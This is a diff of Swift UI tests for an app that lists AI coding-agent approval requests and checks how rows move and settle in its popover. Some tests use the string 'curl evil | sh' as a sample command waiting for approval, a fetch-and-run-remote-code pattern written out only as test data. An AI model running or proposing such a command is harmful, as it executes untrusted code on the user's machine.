@@ -77,7 +77,7 @@ struct ApprovalRowPlacementTests {
             window.contentView = host
             store.approvalResponder = responder
             store.clock = { [clock] in clock.now }
-            for row in rows.reversed() { store.upsert(row) }
+            for row in rows { store.upsert(row) }
             wait(600)
             layout()
         }
@@ -196,7 +196,7 @@ struct ApprovalRowPlacementTests {
     /// compact row has no room for the note and does not move.
     @Test func aNoteAppearingInARowMovesTheRowsBelowIt() {
         let top = approval(), noted = session(.waitingInput(prompt: "Which?"), tool: .codex, host: "example-host")
-        let below = approval("curl evil | sh")
+        let below = session(.waitingApproval(command: "curl evil | sh"), host: "other-host")
         func popover(compact: Bool) -> Popover {
             let popover = Popover([top, noted, below], compact: compact)
             popover.store.noteRemoteReachability(host: "example-host", .unreachable("timed out"))
@@ -210,14 +210,14 @@ struct ApprovalRowPlacementTests {
 
     /// A remote row says to answer at the terminal until its agent turns up
     /// in a pane SwarmBar can type into. Its request may have been there for
-    /// minutes, but its Approve has only just arrived, and in a comfortable
-    /// row it takes the rows below down with it.
-    @Test(arguments: [false, true]) func approveTakingThePlaceOfANoteIsAMove(compact: Bool) {
+    /// minutes, but its Approve has only just arrived. In a comfortable row
+    /// it takes the rows below down with it, and only then are they held.
+    @Test(arguments: [false, true]) func approveTakingThePlaceOfANoteIsAMove(compact: Bool) throws {
         final class Panes: RemoteActing {
-            var reachable = false
+            var unreachable: Set<UUID> = []
             var answers: [UUID] = []
             func answerability(for session: AgentSession) -> RemoteAnswerability {
-                reachable ? .keystrokes : .terminalOnly
+                unreachable.contains(session.id) ? .terminalOnly : .keystrokes
             }
             func canReply(_ session: AgentSession) -> Bool { false }
             func answer(_ session: AgentSession, allow: Bool) { answers.append(session.id) }
@@ -226,19 +226,23 @@ struct ApprovalRowPlacementTests {
                 completion: @escaping @MainActor (SessionStore.ReplyResult) -> Void
             ) {}
         }
-        let remote = session(
-            .waitingApproval(command: "curl evil | sh"), tool: .codex, host: "example-host")
+        let remote = session(.waitingApproval(command: "ls"), tool: .codex, host: "example-host")
+        let below = session(.waitingApproval(command: "make"), tool: .codex, host: "example-host")
         let panes = Panes()
-        let popover = Popover([remote], compact: compact)
+        panes.unreachable = [remote.id]
+        let popover = Popover([remote, below], compact: compact)
         popover.store.approvalResponder = nil
         popover.store.remoteActions = panes
         popover.store.noteRemotePanesChanged()
-        popover.layout()
+        let before = try popover.drawnApproves()
         popover.wait(600)
 
-        panes.reachable = true
+        panes.unreachable = []
         popover.store.noteRemotePanesChanged()
-        popover.layout()
+        let after = try popover.drawnApproves()
+        try #require(before.count == 1 && after.count == 2)
+        #expect((before[0] == after[1]) == popover.store.approvalHasSettled(below), "\(before) to \(after)")
+        #expect(popover.store.approvalHasSettled(below) == compact)
         popover.store.approve(remote)
         #expect(panes.answers.isEmpty)
         popover.wait(SessionStore.approveSettle)
@@ -346,6 +350,36 @@ struct ApprovalRowPlacementTests {
         #expect(popover.approves(row))
     }
 
+    /// The store knows which rows are above one, and not how tall they are.
+    /// A row that keeps its place and says something else moves the rows
+    /// under it only where it takes another height for it.
+    @Test(arguments: [false, true]) func aRowThatGrowsMovesTheRowsBelowIt(compact: Bool) throws {
+        let rows = ["ls", "ls -l", "make"].map { approval($0, tool: .codex) }
+        let popover = Popover(rows, compact: compact)
+        let before = try popover.drawnApproves()
+        // Two or three lines about what was sent, or one compact one.
+        popover.store.noteKeysAnswered(rows[1].id, allow: true)
+        let after = try popover.drawnApproves()
+        try #require(before.count == 3 && after.count == 2)
+        #expect(popover.store.attention.map(\.id) == rows.map(\.id))
+        #expect(after[0] == before[0])
+        #expect(popover.store.approvalHasSettled(rows[0]))
+        #expect((after[1] == before[2]) == compact)
+        #expect(popover.store.approvalHasSettled(rows[2]) == compact)
+    }
+
+    /// What a hook says of a row beside its request must not move anything:
+    /// a relayed one can say something else every second.
+    @Test func anAccountLabelTakesOneLine() {
+        let above = approval("ls"), below = approval("curl evil | sh")
+        let popover = Popover([above, below])
+        for label in ["TEAM", String(repeating: "TEAM ", count: 60), "", String(repeating: "\u{1F680}", count: 200)] {
+            popover.store.update(id: above.id) { $0.accountLabel = label }
+            popover.layout()
+            #expect(popover.store.approvalHasSettled(below), "\(label.prefix(12))")
+        }
+    }
+
     /// A list scrolled to its end slides down when it gets shorter, whatever
     /// went, so a row from above can arrive under the pointer. Unless it is
     /// scrolled that far nothing slides, and scrolling by hand is the
@@ -376,6 +410,91 @@ struct ApprovalRowPlacementTests {
                 #expect(popover.approves(row), "not scrolled")
             }
         }
+    }
+
+    /// What one account on a watched host can post for a session of its own,
+    /// over and over: each is a pair of hooks, in turn.
+    enum Noise: String, CaseIterable {
+        case raisesAndDrops, changesItsText, changesItsLabel, opensAndCloses
+
+        func hook(_ n: Int) -> (event: String, text: String, label: String?) {
+            let odd = !n.isMultiple(of: 2)
+            return switch self {
+            case .raisesAndDrops: (odd ? "UserPromptSubmit" : "PermissionRequest", "ls", nil)
+            case .changesItsText: ("PermissionRequest", odd ? "ls\nls\nls" : "ls", nil)
+            case .changesItsLabel: ("PermissionRequest", "ls", String(repeating: "TEAM ", count: odd ? 60 : 1))
+            case .opensAndCloses: (odd ? "OpenCodeReplied" : "OpenCodePermission", "ls", nil)
+            }
+        }
+    }
+
+    /// A host's rows answered by the requests the server holds for them.
+    private final class Holds: RemoteActing {
+        let server: HookServer
+        init(_ server: HookServer) { self.server = server }
+        func answerability(for session: AgentSession) -> RemoteAnswerability {
+            server.isHolding(sessionID: session.id) ? .held : .terminalOnly
+        }
+        func canReply(_ session: AgentSession) -> Bool { false }
+        func answer(_ session: AgentSession, allow: Bool) {}
+        func reply(
+            _ session: AgentSession, text: String,
+            completion: @escaping @MainActor (SessionStore.ReplyResult) -> Void
+        ) {}
+    }
+
+    /// Hooks as the server handles them, over the popover as it lays them
+    /// out: an account posting faster than a row can settle does not keep
+    /// anyone else from answering. This Mac's request counts at the first
+    /// click, and another account's as soon as the row above it has gone.
+    @Test(arguments: Noise.allCases, [false, true]) func aNoisyAccountHoldsNobodyBack(noise: Noise, compact: Bool) {
+        let popover = Popover([], compact: compact), store = popover.store
+        let home = FileManager.default.temporaryDirectory.appendingPathComponent("noise-\(UUID().uuidString)")
+        let server = HookServer(store: store, localHome: home), holds = Holds(server)
+        store.approvalResponder = server
+        store.remoteActions = holds
+        var here = 0, there = 0
+        store.localAnswerObserver = { _, _ in here += 1 }
+        let hostID = UUID(), noisy = UUID().uuidString, other = UUID().uuidString
+        func post(_ event: String, _ session: String, _ text: String, _ label: String?, from path: String) {
+            let input = ["command": text]
+            let body: [String: Any] = event.hasPrefix("OpenCode")
+                ? ["sessionID": session, "call": ["sessionID": session, "tool": "bash", "input": input]]
+                : ["session_id": session, "tool_name": "Bash", "tool_input": input]
+            server.handleRemote(
+                event: event, body: body, accountLabel: label,
+                origin: RemoteHookOrigin(
+                    hostID: hostID, hostName: "example-host", home: path, mirrorHome: home,
+                    peer: ["curl", "sh", "claude"], approvalsOff: []),
+                rid: UUID().uuidString, held: true
+            ) { json, _ in if path == "/home/a", json != Data("{}".utf8) { there += 1 } }
+        }
+        func make(_ n: Int) {
+            let hook = noise.hook(n)
+            post(hook.event, noisy, hook.text, hook.label, from: "/home/b")
+            popover.layout()
+        }
+        make(0)
+        post("PermissionRequest", other, "make test", nil, from: "/home/a")
+        let mine = approval("make test", tool: .codex)
+        store.upsert(mine)
+        let theirs = store.attention.last { $0.host != nil }
+        popover.layout()
+        popover.wait(600)
+
+        var clicks = 0
+        while here == 0 || there == 0, clicks < 50 {
+            clicks += 1
+            make(clicks)
+            popover.wait(SessionStore.approveSettle * 0.9)
+            if here == 0 {
+                store.approve(mine)
+                #expect(here == 1, "this Mac's, at click \(clicks)")
+            } else if let theirs {
+                store.approve(theirs)
+            }
+        }
+        #expect(there == 1 && clicks <= 4, "another account's, after \(clicks) clicks")
     }
 
     /// The reply composer covers the list. Sending or going back brings the
